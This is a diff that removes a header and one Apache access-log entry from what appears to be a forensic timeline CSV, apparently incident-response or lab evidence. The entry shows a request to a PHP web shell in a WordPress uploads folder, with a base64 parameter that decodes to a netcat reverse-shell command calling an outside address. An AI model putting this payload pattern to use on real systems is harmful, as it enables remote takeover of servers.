@@ -1,2 +1,0 @@
-datetime,timestamp_desc,source,source_long,message,parser,display_name,tag
-2022-01-18T12:40:07.000000+00:00,Recorded Time,LOG,Apache Access Log,http_request: GET /wp-content/uploads/2022/01/yqagisjaqe-1642509481.8663.php?wp_meta=WyJuYyIsICItZSIsICIvYmluL3NoIiwgIjE5Mi4xNjguMTMwLjc3IiwgIjQ0NDQiXQ== HTTP/1.1 from: 172.17.130.196 code: 200 user_agent: python-requests/2.27.1,text/apache_access,OS:evidences\\apache2\\intranet.price.fox.org-access.log.2,-
